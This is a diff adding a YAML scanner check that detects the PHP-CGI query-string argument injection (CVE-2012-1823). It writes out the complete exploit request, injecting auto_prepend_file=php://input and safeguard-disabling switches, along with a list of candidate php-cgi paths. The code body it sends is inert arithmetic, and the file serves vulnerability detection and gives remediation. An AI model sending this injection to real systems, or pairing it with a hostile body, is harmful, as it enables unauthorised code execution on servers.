@@ -1,0 +1,137 @@
+# PHP-CGI query-string argument injection RCE
+# CVE-2012-1823 (+ CVE-2012-2311 incomplete fix, CVE-2012-2335 / CVE-2012-2336 php-wrapper variants)
+#
+# Ported from OpenVAS/Greenbone NVT `2012/gb_php_cgi_2012.nasl`
+# (OID 1.3.6.1.4.1.25623.1.0.103482, GPL-2.0-only). Same request shape and
+# candidate path list (the non-Windows set: `/`, `/index.php` and the
+# php/php4/php5/php-cgi binaries under "", /cgi-bin, /cgi, /php-cgi).
+#
+# PHP before 5.3.12 / 5.4.2 (incomplete fix until 5.3.13 / 5.4.3), when run as
+# CGI, passes a query string that starts with `-` and holds no `=` to php-cgi as
+# command-line switches. `-d auto_prepend_file=php://input` makes PHP run the
+# POST body as code before the requested script.
+#
+# Deviation from the NASL (benign proof, Flo's rule): the body is not
+# `phpinfo()` but an inert arithmetic expression `<?php echo "<marker>".(A*B);?>`
+# with a random marker and random A, B generated per run. A vulnerable target
+# replies with `<marker><A*B>`, a value only real PHP evaluation of our body
+# produces (the body itself never contains it). Nothing is written, no command
+# runs. Intrusive (code is evaluated on the target) → `category: rce`.
+#
+# Raw `tcp_connect`: the query must stay verbatim (`%3d`, `""`), an HTTP client
+# would re-encode it. TLS is wrapped automatically for https services.
+# Distinct from `php-cgi/CVE-2024-4577.yaml` (Windows soft-hyphen bypass of
+# this same bug).
+uid: ea0dfa2c-5b32-47ed-a6b7-820bd78477f5
+name: "PHP-CGI Query-String Argument Injection RCE (CVE-2012-1823)"
+description: |
+  PHP before 5.3.13 and 5.4.x before 5.4.3 running as CGI (e.g. Apache
+  mod_cgi / mod_cgid) treats a query string without `=` as php-cgi
+  command-line switches, so `-d` / `-s` / `-n` can be injected. Injecting
+  `-d allow_url_include=on -d auto_prepend_file=php://input` executes the
+  request body as PHP code. This feed sends an inert arithmetic expression as
+  the body and confirms that the server evaluated it.
+cves: [CVE-2012-1823, CVE-2012-2311, CVE-2012-2335, CVE-2012-2336]
+cvss: 9.8
+severity: critical
+category: rce
+confidence_base: 0.25
+tags: [php, php-cgi, cgi, rce, argument-injection, intrusive, cisa-kev]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2012-1823"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2012-2311"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2012-2335"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2012-2336"
+  - "https://www.cisa.gov/known-exploited-vulnerabilities-catalog"
+  - "https://github.com/projectdiscovery/nuclei-templates/blob/main/http/cves/2012/CVE-2012-1823.yaml"
+  - "https://github.com/rapid7/metasploit-framework/blob/master/modules/exploits/multi/http/php_cgi_arg_injection.rb"
+
+steps:
+  # ── Per-run benign payload + the token only real evaluation produces ─────
+  # body  : `<?php echo "<marker>".(A*B);?>` — 4-digit A, B so the length is fixed
+  # token : `<marker><A*B>` — never present in the body itself
+  - id: build-payload
+    action: script
+    store_as: inj
+    code: |
+      let marker = "n" + rand_hex(5);
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      let body = "<?php echo \"" + marker + "\".(" + a.to_string() + "*" + b.to_string() + ");?>";
+      #{ body: body, len: strlen(body), token: marker + (a * b).to_string() }
+
+  # ── Probe every candidate php-cgi location (NASL list, non-Windows) ──────
+  # Query = the NASL's switch set, verbatim. The loop groups the probe with the
+  # two following steps, and `stop: true` ends it at the first confirmed path.
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    timeout_secs: 10
+    send: "POST {{cgi_path}}?-d+allow_url_include%3don+-d+safe_mode%3doff+-d+suhosin.simulation%3don+-d+disable_functions%3d\"\"+-d+open_basedir%3dnone+-d+auto_prepend_file%3dphp://input+-n HTTP/1.0\r\nHost: {{target_host}}\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: {{inj.len}}\r\n\r\n{{inj.body}}"
+    store_as: probe_resp
+    loop:
+      var: cgi_path
+      over:
+        - /
+        - /index.php
+        - /php
+        - /php4
+        - /php4-cgi
+        - /php4.cgi
+        - /php5
+        - /php5-cgi
+        - /php5.cgi
+        - /php-cgi
+        - /php.cgi
+        - /cgi-bin/php
+        - /cgi-bin/php4
+        - /cgi-bin/php4-cgi
+        - /cgi-bin/php4.cgi
+        - /cgi-bin/php5
+        - /cgi-bin/php5-cgi
+        - /cgi-bin/php5.cgi
+        - /cgi-bin/php-cgi
+        - /cgi-bin/php.cgi
+        - /cgi/php
+        - /cgi/php4
+        - /cgi/php4-cgi
+        - /cgi/php4.cgi
+        - /cgi/php5
+        - /cgi/php5-cgi
+        - /cgi/php5.cgi
+        - /cgi/php-cgi
+        - /cgi/php.cgi
+        - /php-cgi/php
+        - /php-cgi/php4
+        - /php-cgi/php4-cgi
+        - /php-cgi/php4.cgi
+        - /php-cgi/php5
+        - /php-cgi/php5-cgi
+        - /php-cgi/php5.cgi
+        - /php-cgi/php-cgi
+        - /php-cgi/php.cgi
+
+  # ── Did the server EVALUATE our body? (computed token in the reply?) ─────
+  - id: evaluate
+    action: script
+    store_as: check
+    code: |
+      let hay = if type_of(probe_resp.banner) == "string" { probe_resp.banner } else { "" };
+      #{ evaluated: stridx(hay, inj.token) >= 0 }
+
+  - id: confirm
+    action: match
+    source: check.evaluated
+    pattern: "^true$"
+    on_match:
+      finding:
+        title: "PHP-CGI query-string argument injection RCE (CVE-2012-1823)"
+        description: "php-cgi accepted command-line switches from the query string: `-d auto_prepend_file=php://input` made it evaluate the request body as PHP. An inert arithmetic expression sent in the body came back evaluated."
+        remediation: "Upgrade PHP to 5.3.13 / 5.4.3 or later, or stop exposing php-cgi directly (use PHP-FPM / mod_php, or a rewrite rule rejecting query strings that start with '-')."
+        confidence_delta: 0.70
+        qod: 97
+        evidence: "POST {{cgi_path}}?-d+...+auto_prepend_file%3dphp://input — the inert arithmetic body was returned evaluated (PHP code execution confirmed)"
+      stop: true
